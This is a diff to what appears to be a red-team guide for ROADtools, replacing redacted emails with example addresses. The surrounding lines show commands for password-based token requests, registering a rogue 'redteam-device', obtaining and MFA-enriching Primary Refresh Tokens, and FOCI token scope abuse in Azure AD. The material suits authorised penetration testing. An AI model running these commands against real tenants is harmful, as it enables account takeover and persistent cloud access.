@@ -65,7 +65,7 @@ Pick the flow that matches your foothold. Device code supports MFA; ROPC (-u/-p)
 
 ```bash
 # Username/password (legacy, no MFA)
-roadrecon auth -u <EMAIL-REDACTED> -p 'Password123!'
+roadrecon auth -u user@tenant.onmicrosoft.com -p 'Password123!'
 
 # Device-code flow (supports MFA)
 roadrecon auth --device-code
@@ -113,7 +113,7 @@ roadrecon plugin bloodhound
 
 ```bash
 # ROPC: get a Microsoft Graph token for the Azure CLI client
-roadtx gettokens -u <EMAIL-REDACTED> -p 'Password123!' -c azcli -r msgraph
+roadtx gettokens -u user@tenant.com -p 'Password123!' -c azcli -r msgraph
 
 # Device-code style interactive auth for the Teams client to Graph
 roadtx interactiveauth -c msteams -r msgraph
@@ -145,13 +145,13 @@ roadtx getscope -s https://graph.microsoft.com/mail.read --foci
 roadtx device -n redteam-device
 
 # Request a PRT using the device cert/key and user creds
-roadtx prt -u <EMAIL-REDACTED> -p 'Password123!' --key-pem redteam-device.key --cert-pem redteam-device.pem
+roadtx prt -u user@tenant.com -p 'Password123!' --key-pem redteam-device.key --cert-pem redteam-device.pem
 
 # Use the PRT to authenticate a client to a resource (SSO-grade)
 roadtx prtauth -c msteams -r msgraph
 
 # Enrich a PRT with an interactive MFA claim
-roadtx prtenrich -u <EMAIL-REDACTED>
+roadtx prtenrich -u user@tenant.com
 ```
 
 ### Step 8: Inspect tokens
